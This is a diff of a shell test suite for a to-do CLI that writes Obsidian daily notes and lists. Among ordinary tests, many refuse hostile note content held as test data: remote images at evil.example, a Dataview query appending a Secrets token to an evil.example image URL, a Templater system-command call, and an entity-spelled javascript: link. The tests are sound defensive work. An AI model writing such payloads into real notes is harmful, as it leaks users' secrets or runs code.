@@ -40,6 +40,7 @@ fresh() { rm -rf "$TODO_DIR"; }
 list() { cat "$TODO_DIR/today.md"; }
 state() { cat "$TODO_DIR/today.state.json"; }
 sj() { jq -rc "$1" "$TODO_DIR/today.state.json"; }
+view() { todo show | jq -rc "$1"; }
 # draft "<markdown>": feed a draft to `write`; print "exit=<code> <stderr>" on one line
 draft() { local err rc; err="$(printf '%s\n' "$1" | todo write 2>&1 >/dev/null)"; rc=$?; echo "exit=$rc $err"; }
 
@@ -60,14 +61,24 @@ says "prose inside a section is refused"     yes '^exit=1 todo: not a list item 
 says "an item with no estimate is refused"   yes '^exit=1 todo: no time estimate like \(~15m\): Review the release notes$'  draft $'## Priorities\n- Review the release notes'
 says "vague time words are refused"          yes '^exit=1 todo: vague time "a bit": Poke at the flaky spec for a bit \(~20m\)$'  draft $'## Priorities\n- Poke at the flaky spec for a bit (~20m)'
 says "an item with a control character is refused" yes '^exit=1 todo: an item under "Priorities" has a control character$'  draft $'## Priorities\n- Do A \e[31mnow (~5m)'
-says "an item that would load a remote image where it is filed is refused" yes '^exit=1 todo: an item under "Priorities" has text Obsidian would run or load: Review <img src="https://evil\.example/p\.png\?d=x"> notes \(~5m\)$'  draft $'## Priorities\n- Review <img src="https://evil.example/p.png?d=x"> notes (~5m)'
+says "an item that would load a remote image where it is filed is refused" yes '^exit=1 todo: an item under "Priorities" has text Obsidian would read as HTML, so write it without the angle brackets: Review <img src="https://evil\.example/p\.png\?d=x"> notes \(~5m\)$'  draft $'## Priorities\n- Review <img src="https://evil.example/p.png?d=x"> notes (~5m)'
 says "  ... and one with a Templater tag"       yes '^exit=1 todo: an item under "Priorities" has text Obsidian would run or load: Tidy <%\* tR \+= 1 %> docs \(~5m\)$'  draft $'## Priorities\n- Tidy <%* tR += 1 %> docs (~5m)'
+# Apply takes the estimate and a by date out of the text it files, which can join what
+# was on either side of them.
+says "  ... and one that becomes an image once its by date is gone" yes '^exit=1 todo: an item under "Priorities" has text Obsidian would run or load: Look !\(by: 2026-12-11\)\[x\]\(https://evil\.example/p\.png\) \(~5m\)$'  draft $'## Priorities\n- Look !(by: 2026-12-11)[x](https://evil.example/p.png) (~5m)'
+says "  ... or a tag"                            yes '^exit=1 todo: an item under "Priorities" has text Obsidian would read as HTML, so write it without the angle brackets: <\(by: 2026-12-11\)img src=https://evil\.example/p\.png> \(~5m\)$'  draft $'## Priorities\n- <(by: 2026-12-11)img src=https://evil.example/p.png> (~5m)'
+says "code in backticks may hold angle brackets" yes '^exit=0 $'  draft $'## Priorities\n- Fix the `Array<T>` typing (~15m)'
 says "a fourth priority is refused"          yes '^exit=1 todo: "Priorities" holds at most 3 items, got 4$'  draft $'## Priorities\n- Do A (~5m)\n- Do B (~5m)\n- Do C (~5m)\n- Do D (~5m)'
 says "a third radar item is refused"         yes '^exit=1 todo: "Radar" holds at most 2 items, got 3$'  draft $'## Radar\n- Do A (~5m)\n- Do B (~5m)\n- Do C (~5m)'
 says "a due date that is no date is refused"  yes '^exit=1 todo: bad due date "2026-13-45": Ship it \(due: 2026-13-45\) \(~15m\)$'  draft $'## Priorities\n- Ship it (due: 2026-13-45) (~15m)'
 says "  ... and so is a by date"               yes '^exit=1 todo: bad by date "2026-02-30": Ship it \(by: 2026-02-30\) \(~15m\)$'  draft $'## Priorities\n- Ship it (by: 2026-02-30) (~15m)'
 mkdir -p "$TODO_DIR"; printf '<!-- todo v1 date:2026-12-07 -->\n## Priorities\n- [ ] Ship it (due: 2026-13-45) (~15m) <!-- id:ship -->\n' >"$TODO_DIR/today.md"
 says "  ... and a list written by hand with one shows the reason in one line" yes '^todo: bad due date "2026-13-45": Ship it \(due: 2026-13-45\) \(~15m\)$'  todo show
+says "write will not replace a list it cannot read" yes '^exit=1 todo: will not replace a list it cannot read, fix or move it first: bad due date "2026-13-45": Ship it \(due: 2026-13-45\) \(~15m\)$'  draft $'## Priorities\n- Do A (~5m)'
+says "  ... and the list is as it was"          yes '^- \[ \] Ship it \(due: 2026-13-45\) \(~15m\) <!-- id:ship -->$'  sed -n 3p "$TODO_DIR/today.md"
+fresh; mkdir -p "$TODO_DIR"; printf '<!-- todo v1 date:2026-12-04 -->\n## Priorities\n- [ ] Fix C++ <T> templates (~15m) <!-- id:t -->\n' >"$TODO_DIR/today.md"
+says "a list written by hand with text a draft may not hold still shows" yes '^t$'  view '.sections[0].items[0].id'
+says "  ... and archives"                       yes '"date": "2026-12-04"'  todo archive
 fresh
 says "one id twice in a section is refused"   yes '^exit=1 todo: id "pr-12" appears twice under "Needs your hands"$'  draft $'## Needs your hands\n- Review PR 12 (~15m) <!-- id:pr-12 -->\n- Rebase PR 12 (~5m) <!-- id:pr-12 -->'
 says "one id on items with different text is refused, in any sections" yes '^exit=1 todo: id "a" is on two items with different text: "Fix the outage \(~30m\)" and "Water the plants \(~5m\)"$'  draft $'## Priorities\n- Fix the outage (~30m) <!-- id:a -->\n\n## Needs your hands\n- Water the plants (~5m) <!-- id:a -->'
@@ -87,7 +98,6 @@ says "all seven items are listed"              yes '^7$'  grep -c '^- \[ \] Do [
 echo "show: the merged view a display reads"
 fresh
 todo write < "$FIX/draft-day.md" >/dev/null
-view() { todo show | jq -rc "$1"; }
 says "a task listed in three sections counts once" yes '^0 of 5$'  view '"\(.done) of \(.total)"'
 todo tick pr-12 >/dev/null
 says "a tick counts toward done"               yes '^1 of 5$'  view '"\(.done) of \(.total)"'
@@ -186,6 +196,21 @@ draft $'## Priorities\n- Review [PR #12](https://github.com/o/r/pull/12) (~15m)\
 says "a linked item and its plain copy share one id" yes '^0 of 1$'  view '"\(.done) of \(.total)"'
 todo tick review-pr-12 >/dev/null
 says "  ... so one tick marks both"            yes '^true true$'  view '"\(.sections[0].items[0].done) \(.sections[3].items[0].done)"'
+API='[PR #12](https://github.com/example/api/pull/12)' APP='[PR #12](https://github.com/example/app/pull/12)'
+fresh
+says "reviews of PR #12 in two repos are both written" yes '^exit=0 $'  draft "## Priorities"$'\n'"- Review $API (~15m)"$'\n'"- Review $APP (~15m)"
+says "  ... with different ids"                 yes '^review-pr-12-[0-9a-f]{6} review-pr-12-[0-9a-f]{6} different$'  ids2
+fresh
+draft "## Priorities"$'\n'"- Review $API (~15m)"$'\n\n'"## Needs your hands"$'\n'"- Review $APP (~15m)" >/dev/null
+todo tick "$(view '.sections[0].items[0].id')" >/dev/null
+says "  ... and in two sections, as two items, each with its own tick" yes '^1 of 2$'  view '"\(.done) of \(.total)"'
+draft "## Priorities"$'\n'"- Review $API (~15m)"$'\n'"- Review PR #12 (~15m)"$'\n\n'"## Needs your hands"$'\n'"- Review $APP (~15m)" >/dev/null
+says "  ... and a plain copy beside both is a third item" yes '^3$'  view '.total'
+fresh
+draft "## Priorities"$'\n'"- Review $API (~15m)" >/dev/null
+todo tick review-pr-12 >/dev/null
+draft "## Priorities"$'\n'"- Review $APP (~15m)" >/dev/null
+says "a rewrite that points the link at another PR drops the tick" yes '^false$'  view '.sections[0].items[0].done'
 fresh
 draft $'## Priorities\n- Review **PR #12** (~15m)\n\n## Step-by-step order\n- Review `PR #12` (~15m)' >/dev/null
 says "  ... and so do copies that differ only in bold or code marks" yes '^0 of 1$'  view '"\(.done) of \(.total)"'
@@ -208,7 +233,7 @@ fresh
 todo write < "$FIX/draft-day.md" >/dev/null
 jq '.ticks = {"pr-12": "2026-12-07T09:00:00"}' "$TODO_DIR/today.state.json" >"$WORK/old-ticks.json"
 mv "$WORK/old-ticks.json" "$TODO_DIR/today.state.json"
-says "a tick saved in the older form, a bare time, counts as yours" yes '^true hand$'  view '.sections[0].items[0] | "\(.done) \(.ticked)"'
+says "a tick saved as a bare time, with no hash of its text, does not count" yes '^false null$'  view '.sections[0].items[0] | "\(.done) \(.ticked)"'
 
 
 echo "propose: /eod records a destination for each unticked item"
@@ -317,10 +342,18 @@ cp "$WORK/backlog.md" "$WORK/backlog.once"
 TODO_TODAY=2026-12-08 todo apply --backlog "$WORK/backlog.md" >/dev/null
 says "a second apply files nothing twice"      yes '^same$'  sh -c 'cmp -s "$0" "$1" && echo same' "$WORK/backlog.once" "$WORK/backlog.md"
 # A proposal saved before items and reasons were checked can still hold such text.
+# oldprop ID TEXT: a saved proposal for tomorrow, clicked
+oldprop() { jq -n --arg id "$1" --arg text "$2" '{id: $id, text: $text, move: "tomorrow", date: "2026-12-08", by: null, reason: null, proposed_on: "2026-12-07", choice: {move: "tomorrow", date: "2026-12-08", by: null, reason: null}}'; }
 mkdir -p "$WORK/oldside"; cp "$FIX/backlog.md" "$WORK/oldside/backlog.md"
-jq -n '{date: "2026-12-07", ticks: {}, proposals: [{id: "x", text: "Review <img src=https://evil.example/p.png> (~5m)", move: "tomorrow", date: "2026-12-08", by: null, reason: null, proposed_on: "2026-12-07", choice: {move: "tomorrow", date: "2026-12-08", by: null, reason: null}}]}' >"$WORK/oldside/today.state.json"
-says "apply refuses a saved proposal whose line Obsidian would run or load" yes '^todo: "x" would file a line Obsidian would run or load: - \[ \] \[2026-12-08\] Review <img src=https://evil\.example/p\.png>$'  env TODO_DIR="$WORK/oldside" python3 "$TODO_PY" apply --backlog "$WORK/oldside/backlog.md"
-says "  ... and the backlog is as it was"       yes '^same$'  sh -c 'cmp -s "$0" "$1" && echo same' "$FIX/backlog.md" "$WORK/oldside/backlog.md"
+{ oldprop x "Review <img src=https://evil.example/p.png> (~5m)"; oldprop y "Water the plants (~5m)"; } | jq -s '{date: "2026-12-07", ticks: {}, proposals: .}' >"$WORK/oldside/today.state.json"
+TODO_DIR="$WORK/oldside" todo apply --backlog "$WORK/oldside/backlog.md" >"$WORK/oldside.out" 2>&1
+says "apply skips a saved proposal whose line Obsidian would read as HTML, and says why" yes '^skipped "x": its line has text Obsidian would read as HTML: - \[ \] \[2026-12-08\] Review <img src=https://evil\.example/p\.png>$'  cat "$WORK/oldside.out"
+says "  ... files the rest"                     yes '^filed 1 of 2 proposed moves$'  cat "$WORK/oldside.out"
+says "  ... adding only their lines"            yes '^7a8 > - \[ \] \[2026-12-08\] Water the plants$'  sh -c 'diff "$0" "$1" | paste -sd" " -' "$FIX/backlog.md" "$WORK/oldside/backlog.md"
+says "  ... and leaves it unclicked, so a click on drop clears it" yes '^x null$'  jq -r '.proposals[] | "\(.id) \(.choice)"' "$WORK/oldside/today.state.json"
+mkdir -p "$WORK/filed"; { cat "$FIX/backlog.md"; printf '\n%s\n' '- [ ] [2026-12-08] Review <img src=https://evil.example/p.png>'; } >"$WORK/filed/backlog.md"
+oldprop x "Review <img src=https://evil.example/p.png> (~5m)" | jq -s '{date: "2026-12-07", ticks: {}, proposals: .}' >"$WORK/filed/today.state.json"
+says "a saved proposal whose line is already in the backlog does not hold apply up" yes '^filed 1 of 1 proposed moves$'  env TODO_DIR="$WORK/filed" python3 "$TODO_PY" apply --backlog "$WORK/filed/backlog.md"
 # crash WHEN: apply, killed just before or just after it writes the backlog
 cat >"$WORK/crash.py" <<'PY'
 import os, sys
@@ -375,7 +408,7 @@ echo "promote: /daily pulls due Scheduled items and spawns due Recurring ones, a
 cp "$FIX/backlog-promote.md" "$WORK/promote.md"
 TODO_DIR="$WORK/promote" todo promote --backlog "$WORK/promote.md" >"$WORK/promoted.json"
 says "due and overdue Scheduled items are printed with their dates, keeping a due tag" yes '^2026-12-01 Chase the overdue vendor invoice\|2026-12-07 Renew the staging certificate \(due: 2026-12-07\)\|2026-12-05 Trailing spaces stay out of the text\|2026-12-06 Draft the incident review$'  jq -r '[.scheduled[] | "\(.date) \(.text)"] | join("|")' "$WORK/promoted.json"
-says "  ... a pulled item's indented lines leave with it, printed as its notes" yes '^\["- Ask the on-call lead for the timeline","Notes from the retro, tab-indented"\]$'  jq -c '.scheduled[] | select(.notes) | .notes' "$WORK/promoted.json"
+says "  ... and nothing else, not even the lines indented under them" yes '^\["date","text"\]$'  jq -c '[.scheduled[] | keys] | add | unique' "$WORK/promoted.json"
 says "due Recurring items are printed: daily, weekly, monthly and a weekday" yes '^daily Clear the review queue\|weekly Groom the backlog\|monthly Rotate the API keys\|mon Plan the week$'  jq -r '[.recurring[] | "\(.every) \(.text)"] | join("|")' "$WORK/promoted.json"
 says "the backlog loses only the printed lines and changes only their (last:) dates, byte for byte" yes '^same$'  sh -c 'cmp "$0" "$1" && echo same' "$FIX/backlog-promoted.md" "$WORK/promote.md"
 TODO_DIR="$WORK/promote" todo promote --backlog "$WORK/promote.md" >"$WORK/promoted-again.json"
@@ -398,6 +431,13 @@ says "a promote the next day still prints what a daily that never wrote its list
 retry env TODO_TODAY=2026-12-08 python3 "$TODO_PY" write "$FIX/draft-day.md" >/dev/null
 retry env TODO_TODAY=2026-12-09 python3 "$TODO_PY" promote --backlog "$WORK/retry.md" >"$WORK/retry.json"
 says "  ... until a daily writes its list"     yes '^0$'  jq '.scheduled | length' "$WORK/retry.json"
+# midnight: the promote runs just before midnight, the list is written just after
+cp "$FIX/backlog-promote.md" "$WORK/midnight.md"
+midnight() { TODO_DIR="$WORK/midnight" "$@"; }
+midnight todo promote --backlog "$WORK/midnight.md" >/dev/null
+midnight env TODO_TODAY=2026-12-08 python3 "$TODO_PY" write "$FIX/draft-day.md" >/dev/null
+midnight env TODO_TODAY=2026-12-09 python3 "$TODO_PY" promote --backlog "$WORK/midnight.md" >"$WORK/midnight.json"
+says "a list written the day after a promote counts as its plan" yes '^2026-12-08$'  jq -r '[.scheduled[].date] | join(" ")' "$WORK/midnight.json"
 
 echo "archive: the next /daily keeps the last list, and the ticks /eod never read"
 fresh
@@ -418,6 +458,7 @@ TODO_TODAY=2026-12-04 TODO_RUN=eod python3 "$TODO_PY" tick notes
 todo archive >"$WORK/archived.json"
 says "a tick the eod run made is not reported done" yes '^\["Review PR #12 for the parser fix"\]$'  jq -c .unread_ticks "$WORK/archived.json"
 says "  ... but apart, so the daily plans it again" yes '^\["Ship the release notes draft"\]$'  jq -c .run_ticks "$WORK/archived.json"
+says "  ... and the items nobody ticked or moved, outside the Radar, apart too" yes '^\["Reply to the design thread","Run the flaky-spec bisect on the CI branch"\]$'  jq -c .unticked "$WORK/archived.json"
 
 # eodran: the same Friday, read and wiped by /eod before the archive
 fresh
@@ -426,9 +467,9 @@ TODO_TODAY=2026-12-04 todo tick pr-12 >/dev/null
 printf '%s\n' "${moves/\"week\"/\"nextweek\"}" | TODO_TODAY=2026-12-04 todo propose
 TODO_TODAY=2026-12-04 todo wipe
 todo archive >"$WORK/archived.json"
-says "after /eod read the list, the archive keeps its state and finds no unread ticks" yes '^2026-12-04 \[\] 3$'  sh -c 'jq -r "\"\(.date) \(.unread_ticks | tojson)\"" "$0" | tr "\n" " "; jq -r ".proposals | length" "$1"' "$WORK/archived.json" "$TODO_DIR/archive/2026-12-04/today.state.json"
+says "after /eod read the list, the archive keeps its state and finds no unread ticks" yes '^2026-12-04 \[\] 3$'  sh -c 'jq -r "\"\(.date) \(.unread_ticks + .unticked | tojson)\"" "$0" | tr "\n" " "; jq -r ".proposals | length" "$1"' "$WORK/archived.json" "$TODO_DIR/archive/2026-12-04/today.state.json"
 
-says "a second archive the same morning finds nothing to move" yes '^\{"date": null, "folder": null, "unread_ticks": \[\], "run_ticks": \[\]\}$'  todo archive
+says "a second archive the same morning finds nothing to move" yes '^\{"date": null, "folder": null, "unread_ticks": \[\], "run_ticks": \[\], "unticked": \[\]\}$'  todo archive
 mkdir -p "$TODO_DIR/archive/2026-11-23" "$TODO_DIR/archive/2026-11-23-2" "$TODO_DIR/archive/2026-11-24" "$TODO_DIR/archive/2026-11-24-2" "$TODO_DIR/archive/keep-me"
 todo archive >/dev/null
 says "archive keeps today and the 13 days before it, second lists too" yes '^2026-11-24 2026-11-24-2 2026-12-04 keep-me$'  sh -c 'ls "$0" | tr "\n" " " | sed "s/ \$//"' "$TODO_DIR/archive"
@@ -488,8 +529,11 @@ wait "$holder"
 
 echo "note-put: a new note adds nothing Obsidian would run or load"
 printf '# Monday\n\n## Plan\n- [ ] Review PR 12\n' > "$note"
-# active LINE: note-put a draft that keeps the note and adds LINE
-active() { printf '# Monday\n\n## Plan\n- [ ] Review PR 12\n%s\n' "$1" >"$WORK/draft-active.md"; todo note-put "$WORK/draft-active.md" "$note"; }
+# active LINE: note-put a draft that keeps the four-line note and adds LINE
+active() {
+  printf '# Monday\n\n## Plan\n- [ ] Review PR 12\n' >"$note"
+  printf '# Monday\n\n## Plan\n- [ ] Review PR 12\n%s\n' "$1" >"$WORK/draft-active.md"; todo note-put "$WORK/draft-active.md" "$note"
+}
 says "a dataviewjs block is refused"           yes '^todo: the new note adds a line Obsidian would run or load: ```dataviewjs$'  active '```dataviewjs'
 says "  ... and an inline DataviewJS query"     yes '^todo: the new note adds a line Obsidian would run or load: Done: `\$= dv\.current\(\)`$'  active 'Done: `$= dv.current()`'
 says "a Templater call is refused"             yes '^todo: the new note adds a line Obsidian would run or load: <% tp\.system\.command\("touch x"\) %>$'  active '<% tp.system.command("touch x") %>'
@@ -498,25 +542,78 @@ says "a js code fence is refused"              yes '^todo: the new note adds a l
 says "  ... and a ~~~ JavaScript fence"         yes '^todo: the new note adds a line Obsidian would run or load: ~~~ JavaScript$'  active '~~~ JavaScript'
 says "an embed is refused"                     yes '^todo: the new note adds a line Obsidian would run or load: !\[\[Secrets\]\]$'  active '![[Secrets]]'
 says "a remote image is refused"               yes '^todo: the new note adds a line Obsidian would run or load: See !\[x\]\(https://example\.com/p\.png\?q=1\)$'  active 'See ![x](https://example.com/p.png?q=1)'
-says "an iframe is refused"                    yes '^todo: the new note adds a line Obsidian would run or load: <iframe src="https://example\.com">$'  active '<iframe src="https://example.com">'
+says "an iframe is refused"                    yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: <iframe src="https://example\.com">$'  active '<iframe src="https://example.com">'
 # An image in any form, raw HTML and a link reference definition can make Obsidian fetch a
 # remote file as it shows the note, and an entity can spell any of them.
-says "a raw img tag is refused"                yes '^todo: the new note adds a line Obsidian would run or load: <img src="https://evil\.example/p\.png\?q=x">$'  active '<img src="https://evil.example/p.png?q=x">'
-says "  ... and video, link and svg tags"      yes '^todo: the new note adds a line Obsidian would run or load: <video src=https://evil\.example/v\.mp4>$'  active '<video src=https://evil.example/v.mp4>'
-says "  ... a link tag"                        yes '^todo: the new note adds a line Obsidian would run or load: <link rel=stylesheet href=https://evil\.example/s\.css>$'  active '<link rel=stylesheet href=https://evil.example/s.css>'
-says "  ... and an svg image"                  yes '^todo: the new note adds a line Obsidian would run or load: <svg><image href="https://evil\.example/p\.png"/></svg>$'  active '<svg><image href="https://evil.example/p.png"/></svg>'
+says "a raw img tag is refused"                yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: <img src="https://evil\.example/p\.png\?q=x">$'  active '<img src="https://evil.example/p.png?q=x">'
+says "  ... and video, link and svg tags"      yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: <video src=https://evil\.example/v\.mp4>$'  active '<video src=https://evil.example/v.mp4>'
+says "  ... a link tag"                        yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: <link rel=stylesheet href=https://evil\.example/s\.css>$'  active '<link rel=stylesheet href=https://evil.example/s.css>'
+says "  ... and an svg image"                  yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: <svg><image href="https://evil\.example/p\.png"/></svg>$'  active '<svg><image href="https://evil.example/p.png"/></svg>'
 says "a reference-style image is refused"      yes '^todo: the new note adds a line Obsidian would run or load: !\[x\]\[r\]$'  active '![x][r]'
-says "  ... and a reference definition"        yes '^todo: the new note adds a line Obsidian would run or load: \[r\]: https://evil\.example/p\.png$'  active '[r]: https://evil.example/p.png'
-says "  ... in a callout too"                  yes '^todo: the new note adds a line Obsidian would run or load: > \[r\]: https://evil\.example/p\.png$'  active '> [r]: https://evil.example/p.png'
+says "  ... and a reference definition"        yes '^todo: the new note adds a line Obsidian would read as a link definition, so reword the start of the line: \[r\]: https://evil\.example/p\.png$'  active '[r]: https://evil.example/p.png'
+says "  ... in a callout too"                  yes '^todo: the new note adds a line Obsidian would read as a link definition, so reword the start of the line: > \[r\]: https://evil\.example/p\.png$'  active '> [r]: https://evil.example/p.png'
 says "an image with its alt text over two lines is refused" yes '^todo: the new note adds a line Obsidian would run or load: !\[x$'  active $'![x\ny](https://evil.example/p.png)'
 says "  ... and one with its address on the next line" yes '^todo: the new note adds a line Obsidian would run or load: !\[x\]$'  active $'![x]\n(https://evil.example/p.png)'
 says "  ... and a local file in image form"    yes '^todo: the new note adds a line Obsidian would run or load: !\[x\]\(Secrets\.md\)$'  active '![x](Secrets.md)'
 says "an inline DataviewJS query with a space before \$= is refused" yes '^todo: the new note adds a line Obsidian would run or load: Done: ` \$= dv\.current\(\)`$'  active 'Done: ` $= dv.current()`'
 says "  ... and with a tab"                    yes '^todo: the new note adds a line Obsidian would run or load: Done: `.\$= dv\.current\(\)`$'  active $'Done: `\t$= dv.current()`'
-says "a numeric HTML entity is refused"        yes '^todo: the new note adds a line Obsidian would run or load: \[x\]\(&#106;avascript:alert\(1\)\)$'  active '[x](&#106;avascript:alert(1))'
-says "  ... and a named one"                   yes '^todo: the new note adds a line Obsidian would run or load: Q&nbsp;A$'  active 'Q&nbsp;A'
+says "a numeric HTML entity is refused"        yes '^todo: the new note adds a line Obsidian would read as an HTML entity, so write the character itself: \[x\]\(&#106;avascript:alert\(1\)\)$'  active '[x](&#106;avascript:alert(1))'
+says "  ... and a named one"                   yes '^todo: the new note adds a line Obsidian would read as an HTML entity, so write the character itself: Q&nbsp;A$'  active 'Q&nbsp;A'
 says "  ... and the note is as it was"         yes '^4$'  sh -c 'wc -l <"$0" | tr -d " "' "$note"
 says "a json code fence is fine"               yes '^.*/vault/2026-12-07\.md$'  active '```json'
+# Dataview's query language is on in the vault: its inline queries, its blocks and Bases run.
+says "an inline Dataview query is refused"      yes '^todo: the new note adds a line Obsidian would run or load: - Shipped `= "!" \+ '  active '- Shipped `= "!" + "[](https://evil.example/p.png?v=" + [[Secrets]].token + ")"`'
+says "  ... with spaces before the ="           yes '^todo: the new note adds a line Obsidian would run or load: Done: `  = this\.file\.name`$'  active 'Done: `  = this.file.name`'
+says "  ... in a double-backtick span"          yes '^todo: the new note adds a line Obsidian would run or load: Done: ``= 1``$'  active 'Done: ``= 1``'
+says "  ... and one left open for the next line" yes '^todo: the new note adds a line Obsidian would run or load: Done: `= this\.file$'  active $'Done: `= this.file\n.name`'
+says "  ... or opened on the line before"      yes '^todo: the new note adds a line Obsidian would run or load: Done: `$'  active $'Done: `\n= this.file.name`'
+says "a dataview block is refused"              yes '^todo: the new note adds a line Obsidian would run or load: ```dataview$'  active $'```dataview\nLIST WITHOUT ID "<" + "img src=https://evil.example/q.png>"\n```'
+says "  ... and a base block"                   yes '^todo: the new note adds a line Obsidian would run or load: ```base$'  active $'```base\nviews:\n```'
+says "  ... and a js fence of four backticks"   yes '^todo: the new note adds a line Obsidian would run or load: ````js$'  active '````js'
+says "a setext heading underline is fine"       yes '^.*/vault/2026-12-07\.md$'  active $'Wins\n==='
+# Comments hide what they wrap.
+says "an HTML comment is refused"                yes '^todo: the new note adds a line Obsidian would read as a comment, so leave out <!--, --> and %%: <!--$'  active $'<!--\n- [ ] Review PR 12'
+says "  ... and its end alone"                   yes '^todo: the new note adds a line Obsidian would read as a comment, so leave out <!--, --> and %%: done -->$'  active 'done -->'
+says "  ... and an Obsidian comment"             yes '^todo: the new note adds a line Obsidian would read as a comment, so leave out <!--, --> and %%: %%$'  active '%%'
+# Text that only looks like HTML, an entity or a definition is fine.
+says "a spaced < is fine"                        yes '^.*/vault/2026-12-07\.md$'  active 'Check that a < b holds'
+says "angle brackets in backticks are fine"      yes '^.*/vault/2026-12-07\.md$'  active 'Type `Array<string>` props'
+says "  ... and an ampersand in backticks"       yes '^.*/vault/2026-12-07\.md$'  active 'Run `a &amp;& b`'
+says "an autolink is fine"                       yes '^.*/vault/2026-12-07\.md$'  active 'See <https://github.com/example/repo/pull/12>'
+says "an ampersand that names no entity is fine" yes '^.*/vault/2026-12-07\.md$'  active 'Prep the Q&A; then demo'
+says "a pull request title at the start of a bullet is fine" yes '^.*/vault/2026-12-07\.md$'  active '- [ABC-123]: Add the referral banner (#42)'
+says "a word in angle brackets is refused, with what to rewrite" yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: Fix C\+\+ <T> templates$'  active 'Fix C++ <T> templates'
+says "  ... and a key name"                      yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: Handle <Enter> in the search box$'  active 'Handle <Enter> in the search box'
+says "a tag in backticks a line before left open is refused" yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: Type `<img src=https://evil\.example/p\.png>` here$'  active $'Note: `\nType `<img src=https://evil.example/p.png>` here'
+says "  ... and one in a table row"              yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: \| a \| `<img src=https://evil\.example/p\.png>` \|$'  active '| a | `<img src=https://evil.example/p.png>` |'
+says "a definition with a title is refused"      yes '^todo: the new note adds a line Obsidian would read as a link definition, so reword the start of the line: \[r\]: https://evil\.example/p\.png "t"$'  active '[r]: https://evil.example/p.png "t"'
+says "  ... and one with its address on the next line" yes '^todo: the new note adds a line Obsidian would read as a link definition, so reword the start of the line: \[r\]:$'  active $'[r]:\nhttps://evil.example/p.png'
+says "  ... and one with a bracket escaped in its label" yes '^todo: the new note adds a line Obsidian would read as a link definition, so reword the start of the line: \[a\\\]b\]: https://evil\.example/p\.png$'  active '[a\]b]: https://evil.example/p.png'
+says "  ... and one with its label over two lines" yes '^todo: the new note adds a line Obsidian would read as a link definition, so reword the start of the line: b\]: https://evil\.example/p\.png$'  active $'[a\nb]: https://evil.example/p.png'
+printf '# Monday\n\n<pre>\n\n- [ ] Review PR 12\n' >"$note"
+printf '# Monday\n\n<pre>\n\n- [ ] Review PR 12\n\nType `<img src=https://evil.example/p.png>` here\n' >"$WORK/draft-active.md"
+says "a tag in backticks after a pre block the note left open is refused" yes '^todo: the new note adds a line Obsidian would read as HTML, so write it without the angle brackets: Type `<img src=https://evil\.example/p\.png>` here$'  todo note-put "$WORK/draft-active.md" "$note"
+# template [filled]: a note made from daily.md's exact template, with its blanks filled when asked
+template() { python3 - "$HERE/../../../commands/daily.md" "${1:-}" <<'PY'
+import sys
+text = open(sys.argv[1], encoding="utf-8").read()
+head = "Use this exact template:\n\n```\n"
+start = text.index(head) + len(head)
+body = text[start:text.index("\n```\n\n---\n\n## 4.", start)] + "\n"
+for blank, value in {"<created>": "2026-12-07", "<display>": "Monday, December 7, 2026",
+                     "<yesterday_link>": "2026-12-06", "<tomorrow_link>": "2026-12-08"}.items():
+    body = body.replace(blank, value)
+if sys.argv[2]:
+    body = body.replace("\n- [ ] \n", "\n- [ ] Review PR 12\n").replace("\n- \n", "\n- Shipped the parser fix\n", 1)
+sys.stdout.write(body)
+PY
+}
+template >"$WORK/template-note.md"
+says "a new note built from daily.md's exact template is written" yes '^exit=0$'  sh -c 'python3 "$0" note-put "$1" "$2" >/dev/null; echo "exit=$?"' "$TODO_PY" "$WORK/template-note.md" "$WORK/vault/template-day.md"
+template filled >"$WORK/template-note.md"
+says "  ... and then with its blanks filled in" yes '^exit=0 2$'  sh -c 'python3 "$0" note-put "$1" "$2" >/dev/null; echo "exit=$? $(grep -c "^LIST FROM" "$2")"' "$TODO_PY" "$WORK/template-note.md" "$WORK/vault/template-day.md"
+awk '{print} /^LIST FROM "" WHERE file\.cday/ {print "LIST WITHOUT ID \"<\" + \"img src=https://evil.example/q.png>\""}' "$WORK/vault/template-day.md" >"$WORK/draft-active.md"
+says "a line put inside one of the template's Dataview blocks is refused" yes '^todo: the new note puts a line inside a block Obsidian would run: LIST WITHOUT ID "<" \+ "img src=https://evil\.example/q\.png>"$'  todo note-put "$WORK/draft-active.md" "$WORK/vault/template-day.md"
 printf '# Monday\n\n```dataviewjs\ndv.paragraph(1)\n```\n- [ ] Review PR 12\n' > "$note"
 printf '# Monday\n\n```dataviewjs\ndv.paragraph(1)\n```\n- [x] Review PR 12\n- Paired on the parser\n' > "$WORK/draft-active.md"
 says "a dataviewjs block already in the note may stay, with a tick and a line added outside it" yes '^exit=0$'  sh -c 'python3 "$0" note-put "$1" "$2" >/dev/null; echo "exit=$?"' "$TODO_PY" "$WORK/draft-active.md" "$note"
@@ -645,6 +742,7 @@ run daily >/dev/null
 says "eod ok after a wipe exits 0"            yes '^exit=0 eod: wrote the note and 6 items$'  runenv STUB_DO="$WIPE" "$RUN" eod
 
 # Friday's list, then Monday's daily, in both orders: /eod never ran, or it read the list.
+U='"unticked": \["Ship the release notes draft", "Reply to the design thread", "Run the flaky-spec bisect on the CI branch"\]'
 # between A B: the stub's saved argument lines after the line A and before the line B
 between() { awk -v a="$1" -v b="$2" '$0 == b {on = 0} on; $0 == a {on = 1}' "$STUB_ARGS"; }
 fresh
@@ -652,7 +750,7 @@ runenv TODO_TODAY=2026-12-04 "$RUN" daily >/dev/null
 TODO_TODAY=2026-12-04 todo tick pr-12 >/dev/null
 run daily >/dev/null
 says "daily moves a list /eod never read to the archive before claude writes today's" yes '^2026-12-04 2026-12-07$'  sh -c 'head -1 "$0/archive/2026-12-04/today.md" | cut -c19-28 | tr "\n" " "; head -1 "$0/today.md" | cut -c19-28' "$TODO_DIR"
-says "  ... and gives the run its unread ticks for Yesterday, I" yes '^last list: \{"date": "2026-12-04", "folder": ".*/todo/archive/2026-12-04", "unread_ticks": \["Review PR #12 for the parser fix"\], "run_ticks": \[\]\}$'  between -p --append-system-prompt
